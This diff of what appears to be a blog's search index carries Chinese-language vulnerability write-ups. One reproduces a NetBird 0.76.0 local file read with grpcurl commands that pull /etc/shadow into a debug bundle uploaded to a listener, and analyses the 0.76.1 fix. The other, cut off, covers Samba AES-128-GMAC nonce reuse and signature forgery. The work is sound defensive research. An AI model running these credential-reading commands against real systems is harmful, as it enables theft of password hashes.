@@ -218,6 +218,7 @@
         <category>计算机科学</category>
       </categories>
       <tags>
+        <tag>漏洞复现</tag>
         <tag>Adminer</tag>
         <tag>PostgreSQL</tag>
         <tag>PDO</tag>
@@ -225,7 +226,6 @@
         <tag>OpenSSL</tag>
         <tag>NUL byte</tag>
         <tag>RCE</tag>
-        <tag>漏洞复现</tag>
       </tags>
   </entry>
   <entry>
@@ -2555,8 +2555,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>RCE</tag>
         <tag>漏洞复现</tag>
+        <tag>RCE</tag>
         <tag>CVE-2026-160222</tag>
         <tag>kotori</tag>
         <tag>InfluxDB</tag>
@@ -3126,81 +3126,6 @@
       </tags>
   </entry>
   <entry>
-    <title>NetBird 0.76.0 调试包里为什么会出现 /etc/shadow</title>
-    <url>/2026/12/27/netbird-0760-debug-bundle-etc-shadow/</url>
-    <content><![CDATA[<h2 id="netbird-0760-的调试包链"><a class="anchor" href="#netbird-0760-的调试包链">#</a> NetBird 0.76.0 的调试包链</h2>
-<p>12 月 22 日 NetBird 发了 0.76.1，安全公告里写的是一个本地任意文件读（CVE-2026-149154 / GHSA-28q5-j9qm-gx35，CVSS 3.1 5.5，影响 0.75.0 到 0.76.0）。公告把成因归到 RegisterUILog 和 DebugBundle 的配合上，但没给请求样例。我在 netns 里把两个版本各起了一个守护进程，用 uid 65534 调 gRPC 把整条链路跑了一遍，确认只需要两步调用，不需要账号、不需要管理员密码，也不需要外网。</p>
-<a id="more"></a>
-<p><img data-src="/uploads/2026/12/1798404812694-tnfx6-img1_chain.png?v=3" alt="调试包路径" /></p>
-<h2 id="两步调用把文件交出来"><a class="anchor" href="#两步调用把文件交出来">#</a> 两步调用把文件交出来</h2>
-<p>NetBird 桌面端的守护进程以 root 运行，控制面是一个 unix socket（默认 /var/run/netbird.sock）。为了让普通用户身份的桌面 UI 能配置它，这个 socket 对本地所有用户开放，实测 0.76.0 建出来的权限是 0666。</p>
-<p>DebugBundle 本来是为了收集日志排障：它会打一个 zip，里面有配置、状态、路由、pprof 等，还允许调用者给一个 uploadURL，把包上传走。0.76.0 里有两处没设防：</p>
-<ul>
-<li>RegisterUILog (path) 接收调用者给的任意路径，只记下来，不做任何校验。守护进程之后会把它当成「UI 的日志文件」读。</li>
-<li>DebugBundle 打开这个路径时用的是守护进程自己的权限（root），把它写进 zip 的 gui-client.log，然后按 uploadURL 上传。</li>
-</ul>
-<p>于是攻击者把这两步拼起来：注册 /etc/shadow，再要一个上传到 127.0.0.1 的调试包。</p>
-<p>顺带一提，uiLogPath 是 last-writer-wins：谁后调 RegisterUILog，路径就是谁的。桌面上正常运行的 UI 注册的日志路径，另一个本地用户可以直接覆盖。</p>
-<p>socket 权限 0666 不是疏忽：桌面 UI 以登录用户的身份运行，登录、改配置、切 profile 都要走这个 socket。所以 0.76.1 没有去收紧 socket 权限，而是在每个敏感操作上补判断。</p>
-<h2 id="在-netns-里起守护进程"><a class="anchor" href="#在-netns-里起守护进程">#</a> 在 netns 里起守护进程</h2>
-<p>测试在隔离 netns 里做（只有 lo），避免碰宿主。守护进程用 0.76.0 的 linux/amd64 二进制，socket 指到 /run/nblab/netbird.sock；grpcurl 用 v0.76.0 的 client/proto/daemon.proto 调，客户端以 uid 65534 运行。上传端是一个几十行的 Python HTTP 服务：GET 时回 {&quot;url&quot;: &quot;...&quot;, &quot;key&quot;: &quot;...&quot;}，PUT 时把包存下来。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">ip netns <span class="built_in">exec</span> nblab ./netbird-0.76.0 service run \</span><br><span class="line">  --config /root/nb/default.json \</span><br><span class="line">  --daemon-addr unix:///run/nblab/netbird.sock --log-file console</span><br><span class="line"></span><br><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;path&quot;:&quot;/etc/shadow&quot;&#125;&#x27;</span> /run/nblab/netbird.sock \</span><br><span class="line">  daemon.DaemonService/RegisterUILog</span><br></pre></td></tr></table></figure>
-<p>第一条返回 {}，守护进程日志写的是：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">INFO client/server/debug.go:146: registered UI log path: /etc/shadow</span><br></pre></td></tr></table></figure>
-<h2 id="上传到本机回环"><a class="anchor" href="#上传到本机回环">#</a> 上传到本机回环</h2>
-<p>第二步把 uploadURL 指到本机监听端口：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;anonymize&quot;:false,&quot;systemInfo&quot;:true,&quot;uploadURL&quot;:&quot;http://127.0.0.1:18080/&quot;&#125;&#x27;</span> \</span><br><span class="line">  /run/nblab/netbird.sock daemon.DaemonService/DebugBundle</span><br></pre></td></tr></table></figure>
-<p>返回：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;path&quot;</span>: <span class="string">&quot;/tmp/netbird.debug.3618925541.zip&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;uploadedKey&quot;</span>: <span class="string">&quot;lab-key-1&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>上传协议分两步：守护进程先 GET <uploadURL>?id=&lt;sha256 (managementURL)&gt;，从返回的 JSON 里取 url 字段，再把 zip PUT 过去。监听端收到了 26,528 字节的 PUT，解开就是调试包。zip 是在临时目录生成的 netbird.debug.&lt; 随机数 &gt;.zip，属主 root、权限 0600，但内容已经通过 PUT 发出来了。gui-client.log 有 34 行，第一行是：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">root:$1$…:20795:0:99999:7:::</span><br></pre></td></tr></table></figure>
-<p>包里其它文件是 config.txt、status.txt、interfaces.txt、routes.txt、resolv.conf、sysctls.txt、stack_trace.txt 和几个 pprof。</p>
-<p>这里有个变体值得记一笔：0.76.0 打开 UI 日志时跟普通 os.Open 一样，会跟随符号链接。我放了一个 /tmp/nblab/sym/gui-client.log -&gt; /etc/shadow 的链接，RegisterUILog 传这个路径，结果一样把 shadow 读出来。也就是说，就算只补一个文件名后缀检查，链接这条仍然走得通。</p>
-<h2 id="0761-改了三处"><a class="anchor" href="#0761-改了三处">#</a> 0.76.1 改了三处</h2>
-<p><img data-src="/uploads/2026/12/1798404816548-bod4q-img2_gates.png?v=3" alt="三处校验" /></p>
-<p>PR #6975 把这条链拆成三个点。</p>
-<p>第一处是 RegisterUILog 本身（client/server/debug.go）。它现在要求控制通道能识别调用者（unix socket 上的 SO_PEERCRED），并要求路径是绝对路径、本地路径，文件名必须是 gui-client.log，UNC 和设备路径也拒绝：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> _, ok := ipcauth.CallerIdentity(callerCtx); !ok &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Error(codes.PermissionDenied,</span><br><span class="line">        <span class="string">&quot;registering a UI log path requires a control channel that carries the caller&#x27;s identity&quot;</span>)</span><br><span class="line">&#125;</span><br><span class="line">path := filepath.Clean(req.GetPath())</span><br><span class="line"><span class="keyword">if</span> !filepath.IsAbs(path) || filepath.Base(path) != uiLogFileName &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Errorf(codes.InvalidArgument, <span class="string">&quot;UI log path must be an absolute path ending in %s&quot;</span>, uiLogFileName)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>第二处在打包时（client/internal/ipcauth/ownedfile_unix.go）。它用 O_NOFOLLOW|O_NONBLOCK 打开，再对打开后的 fd 做 stat，要求普通文件且 st_uid 等于调用者 uid，root 例外：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">f, err := os.OpenFile(path, os.O_RDONLY|syscall.O_NOFOLLOW|syscall.O_NONBLOCK, <span class="number">0</span>)</span><br><span class="line">...</span><br><span class="line">stat, ok := info.Sys().(*syscall.Stat_t)</span><br><span class="line">...</span><br><span class="line"><span class="keyword">return</span> stat.Uid == id.UID, <span class="literal">nil</span></span><br></pre></td></tr></table></figure>
-<p>第三处是上传地址（client/server/debug_gate.go）。只允许 https；默认的官方上传服务（<span class="exturl" data-url="aHR0cDovL3VwbG9hZC5kZWJ1Zy5uZXRiaXJkLmlv">upload.debug.netbird.io</span>）继续对所有人开放，其他主机和 --upload-bundle-insecure 都要求 root。</p>
-<p>三处对应公告里的三条：限制注册路径、以请求者身份打开日志、限制上传目的地。只做文件名检查是不够的，符号链接那条照样能把文件读出来；三处一起改，链才断。</p>
-<h2 id="0761-上重跑"><a class="anchor" href="#0761-上重跑">#</a> 0.76.1 上重跑</h2>
-<p><img data-src="/uploads/2026/12/1798404820531-ray7u-img3_compare.png?v=3" alt="版本对照" /></p>
-<p>用同一套命令、同一份 proto 再打 0.76.1，三处都换成了具体错误：</p>
-<ul>
-<li>RegisterUILog (/etc/shadow) 返回 InvalidArgument：UI log path must be an absolute path ending in gui-client.log</li>
-<li>uploadURL 用 http 返回 InvalidArgument：upload URL must use https, got scheme &quot;http&quot;</li>
-<li>uploadURL 用 https 但非默认主机返回 PermissionDenied：Uploading a debug bundle to an upload service other than the default one requires root.</li>
-<li>注册 root 名下的 gui-client.log 时注册能过，打包时日志报「... is not owned by the caller (uid=65534 gid=65534)」，文件没进包</li>
-<li>符号链接那条报 too many levels of symbolic links（O_NOFOLLOW 拦下）</li>
-<li>在 /var/tmp 里给 /etc/shadow 建硬链接（同名 gui-client.log），注册能过，打包同样报 not owned by the caller</li>
-<li>调用者自己名下、名为 gui-client.log 的文件照常进包；默认官方上传地址对普通调用者放行（netns 里没网，连接失败停在 dial 阶段）</li>
-</ul>
-<h2 id="同一个-socket-上的其它-rpc"><a class="anchor" href="#同一个-socket-上的其它-rpc">#</a> 同一个 socket 上的其它 RPC</h2>
-<p>顺着这条线，我把 0.76.0 的 DaemonService 里其它接口也以 uid 65534 点了一遍。这个 socket 本来就对本地用户开放（桌面 UI 以普通用户身份跑），所以不能靠「未鉴权」三个字下结论，要看每个接口有没有单独做权限判断。实测：</p>
-<ul>
-<li>Status、GetLogLevel、SetLogLevel、GetFeatures、ForwardingRules、GetActiveProfile 都直接返回</li>
-<li>CleanState (all=true) 返回 {}，会清掉状态；AddProfile (username=&quot;root&quot;, ...) 返回一个 id，并在 /var/lib/netbird/root/ 下写出一个 profile 文件；SwitchProfile (username=&quot;root&quot;, ...) 也返回成功</li>
-<li>SetConfig 里把 root 配置的 managementUrl 改成另一个地址返回 {}，配置文件确实被改写；但同一接口把 serverSSHAllowed 设成 true 会被拒：Enabling the NetBird SSH server requires root.</li>
-<li>0.76.1 对 CleanState、AddProfile 这几条没有变化，PR 只动了调试包这条路</li>
-</ul>
-<p>这说明守护进程是按「每个操作值不值得拦」来加判断的，不是按调用者身份统一鉴权。调试包这条链恰好两个操作都没设防，才被串成任意文件读。SetConfig 能改 managementUrl 这一点是否算问题，要看桌面端的使用模型，公告里没有提，这里只记现象。</p>
-<h2 id="怎么修"><a class="anchor" href="#怎么修">#</a> 怎么修</h2>
-<p>0.76.1 已经包含三处修改，升级即可。暂时升不了的环境，得明白这条链依赖的是 socket 对本地用户可写，把权限收紧会影响桌面 UI；更实际的做法是盯住 0.76.1 的发布，或者把跑 NetBird 的账号单独隔开。</p>
-<p>（披露：GHSA-28q5-j9qm-gx35，报告者 Frederick Stempfle / Whitelisthackers。）</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞复现</tag>
-        <tag>漏洞分析</tag>
-        <tag>NetBird</tag>
-        <tag>Linux</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>nginx CVE-2026-141128 源码分析：TLS 1.3 keepalive 指针错位和 27 字节窗口</title>
     <url>/2026/12/22/nginx-tls13-keepalive-saved-write-handler-cve-2026-141128/</url>
     <content><![CDATA[<h2 id="问题背景与修复提交"><a class="anchor" href="#问题背景与修复提交">#</a> 问题背景与修复提交</h2>
@@ -3277,6 +3202,81 @@
         <tag>TLS 1.3</tag>
         <tag>CVE-2026-141128</tag>
         <tag>事件驱动</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>NetBird 0.76.0 调试包里为什么会出现 /etc/shadow</title>
+    <url>/2026/12/27/netbird-0760-debug-bundle-etc-shadow/</url>
+    <content><![CDATA[<h2 id="netbird-0760-的调试包链"><a class="anchor" href="#netbird-0760-的调试包链">#</a> NetBird 0.76.0 的调试包链</h2>
+<p>12 月 22 日 NetBird 发了 0.76.1，安全公告里写的是一个本地任意文件读（CVE-2026-149154 / GHSA-28q5-j9qm-gx35，CVSS 3.1 5.5，影响 0.75.0 到 0.76.0）。公告把成因归到 RegisterUILog 和 DebugBundle 的配合上，但没给请求样例。我在 netns 里把两个版本各起了一个守护进程，用 uid 65534 调 gRPC 把整条链路跑了一遍，确认只需要两步调用，不需要账号、不需要管理员密码，也不需要外网。</p>
+<a id="more"></a>
+<p><img data-src="/uploads/2026/12/1798404812694-tnfx6-img1_chain.png?v=3" alt="调试包路径" /></p>
+<h2 id="两步调用把文件交出来"><a class="anchor" href="#两步调用把文件交出来">#</a> 两步调用把文件交出来</h2>
+<p>NetBird 桌面端的守护进程以 root 运行，控制面是一个 unix socket（默认 /var/run/netbird.sock）。为了让普通用户身份的桌面 UI 能配置它，这个 socket 对本地所有用户开放，实测 0.76.0 建出来的权限是 0666。</p>
+<p>DebugBundle 本来是为了收集日志排障：它会打一个 zip，里面有配置、状态、路由、pprof 等，还允许调用者给一个 uploadURL，把包上传走。0.76.0 里有两处没设防：</p>
+<ul>
+<li>RegisterUILog (path) 接收调用者给的任意路径，只记下来，不做任何校验。守护进程之后会把它当成「UI 的日志文件」读。</li>
+<li>DebugBundle 打开这个路径时用的是守护进程自己的权限（root），把它写进 zip 的 gui-client.log，然后按 uploadURL 上传。</li>
+</ul>
+<p>于是攻击者把这两步拼起来：注册 /etc/shadow，再要一个上传到 127.0.0.1 的调试包。</p>
+<p>顺带一提，uiLogPath 是 last-writer-wins：谁后调 RegisterUILog，路径就是谁的。桌面上正常运行的 UI 注册的日志路径，另一个本地用户可以直接覆盖。</p>
+<p>socket 权限 0666 不是疏忽：桌面 UI 以登录用户的身份运行，登录、改配置、切 profile 都要走这个 socket。所以 0.76.1 没有去收紧 socket 权限，而是在每个敏感操作上补判断。</p>
+<h2 id="在-netns-里起守护进程"><a class="anchor" href="#在-netns-里起守护进程">#</a> 在 netns 里起守护进程</h2>
+<p>测试在隔离 netns 里做（只有 lo），避免碰宿主。守护进程用 0.76.0 的 linux/amd64 二进制，socket 指到 /run/nblab/netbird.sock；grpcurl 用 v0.76.0 的 client/proto/daemon.proto 调，客户端以 uid 65534 运行。上传端是一个几十行的 Python HTTP 服务：GET 时回 {&quot;url&quot;: &quot;...&quot;, &quot;key&quot;: &quot;...&quot;}，PUT 时把包存下来。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">ip netns <span class="built_in">exec</span> nblab ./netbird-0.76.0 service run \</span><br><span class="line">  --config /root/nb/default.json \</span><br><span class="line">  --daemon-addr unix:///run/nblab/netbird.sock --log-file console</span><br><span class="line"></span><br><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;path&quot;:&quot;/etc/shadow&quot;&#125;&#x27;</span> /run/nblab/netbird.sock \</span><br><span class="line">  daemon.DaemonService/RegisterUILog</span><br></pre></td></tr></table></figure>
+<p>第一条返回 {}，守护进程日志写的是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">INFO client/server/debug.go:146: registered UI log path: /etc/shadow</span><br></pre></td></tr></table></figure>
+<h2 id="上传到本机回环"><a class="anchor" href="#上传到本机回环">#</a> 上传到本机回环</h2>
+<p>第二步把 uploadURL 指到本机监听端口：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;anonymize&quot;:false,&quot;systemInfo&quot;:true,&quot;uploadURL&quot;:&quot;http://127.0.0.1:18080/&quot;&#125;&#x27;</span> \</span><br><span class="line">  /run/nblab/netbird.sock daemon.DaemonService/DebugBundle</span><br></pre></td></tr></table></figure>
+<p>返回：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;path&quot;</span>: <span class="string">&quot;/tmp/netbird.debug.3618925541.zip&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;uploadedKey&quot;</span>: <span class="string">&quot;lab-key-1&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>上传协议分两步：守护进程先 GET <uploadURL>?id=&lt;sha256 (managementURL)&gt;，从返回的 JSON 里取 url 字段，再把 zip PUT 过去。监听端收到了 26,528 字节的 PUT，解开就是调试包。zip 是在临时目录生成的 netbird.debug.&lt; 随机数 &gt;.zip，属主 root、权限 0600，但内容已经通过 PUT 发出来了。gui-client.log 有 34 行，第一行是：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">root:$1$…:20795:0:99999:7:::</span><br></pre></td></tr></table></figure>
+<p>包里其它文件是 config.txt、status.txt、interfaces.txt、routes.txt、resolv.conf、sysctls.txt、stack_trace.txt 和几个 pprof。</p>
+<p>这里有个变体值得记一笔：0.76.0 打开 UI 日志时跟普通 os.Open 一样，会跟随符号链接。我放了一个 /tmp/nblab/sym/gui-client.log -&gt; /etc/shadow 的链接，RegisterUILog 传这个路径，结果一样把 shadow 读出来。也就是说，就算只补一个文件名后缀检查，链接这条仍然走得通。</p>
+<h2 id="0761-改了三处"><a class="anchor" href="#0761-改了三处">#</a> 0.76.1 改了三处</h2>
+<p><img data-src="/uploads/2026/12/1798404816548-bod4q-img2_gates.png?v=3" alt="三处校验" /></p>
+<p>PR #6975 把这条链拆成三个点。</p>
+<p>第一处是 RegisterUILog 本身（client/server/debug.go）。它现在要求控制通道能识别调用者（unix socket 上的 SO_PEERCRED），并要求路径是绝对路径、本地路径，文件名必须是 gui-client.log，UNC 和设备路径也拒绝：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> _, ok := ipcauth.CallerIdentity(callerCtx); !ok &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Error(codes.PermissionDenied,</span><br><span class="line">        <span class="string">&quot;registering a UI log path requires a control channel that carries the caller&#x27;s identity&quot;</span>)</span><br><span class="line">&#125;</span><br><span class="line">path := filepath.Clean(req.GetPath())</span><br><span class="line"><span class="keyword">if</span> !filepath.IsAbs(path) || filepath.Base(path) != uiLogFileName &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Errorf(codes.InvalidArgument, <span class="string">&quot;UI log path must be an absolute path ending in %s&quot;</span>, uiLogFileName)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>第二处在打包时（client/internal/ipcauth/ownedfile_unix.go）。它用 O_NOFOLLOW|O_NONBLOCK 打开，再对打开后的 fd 做 stat，要求普通文件且 st_uid 等于调用者 uid，root 例外：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">f, err := os.OpenFile(path, os.O_RDONLY|syscall.O_NOFOLLOW|syscall.O_NONBLOCK, <span class="number">0</span>)</span><br><span class="line">...</span><br><span class="line">stat, ok := info.Sys().(*syscall.Stat_t)</span><br><span class="line">...</span><br><span class="line"><span class="keyword">return</span> stat.Uid == id.UID, <span class="literal">nil</span></span><br></pre></td></tr></table></figure>
+<p>第三处是上传地址（client/server/debug_gate.go）。只允许 https；默认的官方上传服务（<span class="exturl" data-url="aHR0cDovL3VwbG9hZC5kZWJ1Zy5uZXRiaXJkLmlv">upload.debug.netbird.io</span>）继续对所有人开放，其他主机和 --upload-bundle-insecure 都要求 root。</p>
+<p>三处对应公告里的三条：限制注册路径、以请求者身份打开日志、限制上传目的地。只做文件名检查是不够的，符号链接那条照样能把文件读出来；三处一起改，链才断。</p>
+<h2 id="0761-上重跑"><a class="anchor" href="#0761-上重跑">#</a> 0.76.1 上重跑</h2>
+<p><img data-src="/uploads/2026/12/1798404820531-ray7u-img3_compare.png?v=3" alt="版本对照" /></p>
+<p>用同一套命令、同一份 proto 再打 0.76.1，三处都换成了具体错误：</p>
+<ul>
+<li>RegisterUILog (/etc/shadow) 返回 InvalidArgument：UI log path must be an absolute path ending in gui-client.log</li>
+<li>uploadURL 用 http 返回 InvalidArgument：upload URL must use https, got scheme &quot;http&quot;</li>
+<li>uploadURL 用 https 但非默认主机返回 PermissionDenied：Uploading a debug bundle to an upload service other than the default one requires root.</li>
+<li>注册 root 名下的 gui-client.log 时注册能过，打包时日志报「... is not owned by the caller (uid=65534 gid=65534)」，文件没进包</li>
+<li>符号链接那条报 too many levels of symbolic links（O_NOFOLLOW 拦下）</li>
+<li>在 /var/tmp 里给 /etc/shadow 建硬链接（同名 gui-client.log），注册能过，打包同样报 not owned by the caller</li>
+<li>调用者自己名下、名为 gui-client.log 的文件照常进包；默认官方上传地址对普通调用者放行（netns 里没网，连接失败停在 dial 阶段）</li>
+</ul>
+<h2 id="同一个-socket-上的其它-rpc"><a class="anchor" href="#同一个-socket-上的其它-rpc">#</a> 同一个 socket 上的其它 RPC</h2>
+<p>顺着这条线，我把 0.76.0 的 DaemonService 里其它接口也以 uid 65534 点了一遍。这个 socket 本来就对本地用户开放（桌面 UI 以普通用户身份跑），所以不能靠「未鉴权」三个字下结论，要看每个接口有没有单独做权限判断。实测：</p>
+<ul>
+<li>Status、GetLogLevel、SetLogLevel、GetFeatures、ForwardingRules、GetActiveProfile 都直接返回</li>
+<li>CleanState (all=true) 返回 {}，会清掉状态；AddProfile (username=&quot;root&quot;, ...) 返回一个 id，并在 /var/lib/netbird/root/ 下写出一个 profile 文件；SwitchProfile (username=&quot;root&quot;, ...) 也返回成功</li>
+<li>SetConfig 里把 root 配置的 managementUrl 改成另一个地址返回 {}，配置文件确实被改写；但同一接口把 serverSSHAllowed 设成 true 会被拒：Enabling the NetBird SSH server requires root.</li>
+<li>0.76.1 对 CleanState、AddProfile 这几条没有变化，PR 只动了调试包这条路</li>
+</ul>
+<p>这说明守护进程是按「每个操作值不值得拦」来加判断的，不是按调用者身份统一鉴权。调试包这条链恰好两个操作都没设防，才被串成任意文件读。SetConfig 能改 managementUrl 这一点是否算问题，要看桌面端的使用模型，公告里没有提，这里只记现象。</p>
+<h2 id="怎么修"><a class="anchor" href="#怎么修">#</a> 怎么修</h2>
+<p>0.76.1 已经包含三处修改，升级即可。暂时升不了的环境，得明白这条链依赖的是 socket 对本地用户可写，把权限收紧会影响桌面 UI；更实际的做法是盯住 0.76.1 的发布，或者把跑 NetBird 的账号单独隔开。</p>
+<p>（披露：GHSA-28q5-j9qm-gx35，报告者 Frederick Stempfle / Whitelisthackers。）</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>漏洞分析</tag>
+        <tag>NetBird</tag>
+        <tag>Linux</tag>
       </tags>
   </entry>
   <entry>
@@ -3553,11 +3553,11 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>RCE</tag>
         <tag>漏洞复现</tag>
+        <tag>沙箱逃逸</tag>
+        <tag>RCE</tag>
         <tag>漏洞分析</tag>
         <tag>Node.js</tag>
-        <tag>沙箱逃逸</tag>
       </tags>
   </entry>
   <entry>
@@ -4497,101 +4497,6 @@
       </tags>
   </entry>
   <entry>
-    <title>Samba 4.23.13 上的 AES-128-GMAC nonce 重用验证与补丁分析</title>
-    <url>/2026/12/25/smb3-aes128-gmac-nonce-reuse-cve-2026-126983/</url>
-    <content><![CDATA[<h2 id="问题概览"><a class="anchor" href="#问题概览">#</a> 问题概览</h2>
-<p>SMB 3.1.1 的 AES-128-GMAC 签名直接由 MessageId 和方向位拼出 nonce： <code>nonce = LE64(MessageId) || LE32(flags &amp; 1)</code> 。问题在于 MessageId 只在单条连接内唯一，会话签名密钥却是跨连接共用的。同一个会话绑定到第二条连接时，新连接的 MessageId 从 1 重新计数，绑定用的 SESSION_SETUP 却继续使用原会话密钥签名。同一把密钥搭配同一个 nonce 签了两条不同消息，GMAC 的安全前提就此失效。</p>
-<p>实验在 Samba 4.23.13 上走完了完整验证流程：通过三次 multichannel bind 收集到三条 nonce 相同、内容不同的响应，据此恢复出 GHASH 子密钥 H；随后从一条已知的 mid=7 请求签名里提取 E_K (J0₇)，在另一条通道的 mid=7 位置发出伪造的 TREE_CONNECT，服务器返回了 STATUS_SUCCESS。此外还验证了一条不依赖 multichannel 的路径：Samba 会使用受害会话的密钥去签名指向该会话的 SESSION_SETUP 错误响应，且 MessageId 由攻击者指定，即使关闭 multichannel 也能收集到同 nonce 的多个签名。</p>
-<a id="more"></a>
-<h2 id="gmac-的-nonce-为什么会重复"><a class="anchor" href="#gmac-的-nonce-为什么会重复">#</a> GMAC 的 nonce 为什么会重复</h2>
-<p>SMB 3.1.1 支持协商签名算法，NEGOTIATE 请求中携带 0x0008（SMB2_SIGNING_CAPABILITIES）上下文，双方从以下三种算法里选择：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">0x0000  HMAC-SHA256     （&lt;= 3.0.2 的默认）</span><br><span class="line">0x0001  AES-128-CMAC    （&gt;= 3.0.2 的默认）</span><br><span class="line">0x0002  AES-128-GMAC    （只有 3.1.1 有）</span><br></pre></td></tr></table></figure>
-<p>Samba 从 4.15.0 起支持 AES-128-GMAC，并在  <code>server smb3 signing algorithms</code>  和  <code>client smb3 signing algorithms</code>  的默认列表中将它排在首位。两台默认配置的 Samba 启用 SMB 3.1.1 通信时，最终协商出的就是 GMAC。</p>
-<p>GMAC 相当于只保留认证部分的 AES-GCM，把 Signature 字段清零后的整条 PDU 作为 AAD，计算 16 字节 tag。它的 12 字节 nonce 定义如下：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">nonce = LE64(MessageId) || LE32(flags &amp; 1)      // bit0: 服务器→客户端；bit1: SMB2 CANCEL</span><br></pre></td></tr></table></figure>
-<p>这是 MS-SMB2 规范里的固定格式。GCM/GMAC 要求同一把密钥下 nonce 绝不重复，一旦发生重复，将两个 tag 异或即可消去掩码并解出 GHASH 的乘法子密钥 H，后续便能伪造任意消息的签名。</p>
-<p>单个连接内 MessageId 单调递增，不会出现冲突。隐患出在作用域不匹配：签名密钥属于会话级别，MessageId 属于连接级别。</p>
-<h2 id="两种触发路径"><a class="anchor" href="#两种触发路径">#</a> 两种触发路径</h2>
-<h3 id="路径-amultichannel-会话绑定"><a class="anchor" href="#路径-amultichannel-会话绑定">#</a> 路径 A：multichannel 会话绑定</h3>
-<p>SMB Multichannel 允许同一个会话绑定到多条连接。按 MS-SMB2 3.3.5.2.4 的规定，新连接发来带 SMB2_SESSION_FLAG_BINDING（0x0002）的 SESSION_SETUP 时，服务器必须使用<strong>该会话的 Session.SigningKey</strong> 验签，请求和对应的 MPR 响应也由这把会话密钥签名。</p>
-<p>每建立一次新连接并绑定，MessageId 都从 1 重新开始，签名密钥却仍是原来的 K，两次 bind 就会在 mid=1 上复用同一个 nonce。会话 ID 和 ClientGuid 都出现在明文头里，中间人不需要持有任何密钥，只需新建连接发起 bind 就能诱导服务器用会话密钥签发响应。攻击者也可以主动中断客户端的辅助通道，促使客户端重连并重新 bind。</p>
-<h3 id="路径-bsession_setup-错误响应签名"><a class="anchor" href="#路径-bsession_setup-错误响应签名">#</a> 路径 B：SESSION_SETUP 错误响应签名</h3>
-<p>在 Samba 的调度逻辑里，SESSION_SETUP 属于特例：进行通用签名校验时请求尚未绑定到 session 对象，因此跳过了前置验签。攻击者可以随意打开一条新连接，发送一条 SessionId 设为受害会话、Signature 随便填 16 字节的 SESSION_SETUP。服务器查到对应 session 后，会用受害会话的签名密钥为错误响应签名，而且 MessageId 完全由攻击者控制。</p>
-<p>这条路径不依赖 multichannel。构造三种不同形状的请求，就能触发三种不同的错误状态码，从而在同一个 MessageId 下得到三条内容不同、tag 各异的响应：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">plain   status=0xc0000203   （普通 SESSION_SETUP，带一个 SPNEGO blob）</span><br><span class="line">bind    status=0xc00000d0   （带 BINDING flag）</span><br><span class="line">noblob  status=0xc000000d   （SecurityBufferOffset/Length 都不给）</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798231810200-gdqkv-gmac-fig1.png?v=2" alt="两条 nonce 重用路径与 GHASH 密钥恢复流程" /></p>
-<h2 id="samba-42313-实验记录"><a class="anchor" href="#samba-42313-实验记录">#</a> Samba 4.23.13 实验记录</h2>
-<p>服务端为自行编译的 Samba 4.23.13，配置  <code>server min protocol = SMB3_11</code> 、 <code>server multi channel support = yes</code> 、 <code>server smb3 signing algorithms = AES-128-GMAC AES-128-CMAC</code> 。客户端借助 impacket 的 NTLM 实现构造原始 SMB2 报文，并自行计算签名。</p>
-<h3 id="三次-bind-产生同-nonce-不同-tag"><a class="anchor" href="#三次-bind-产生同-nonce-不同-tag">#</a> 三次 bind 产生同 nonce 不同 tag</h3>
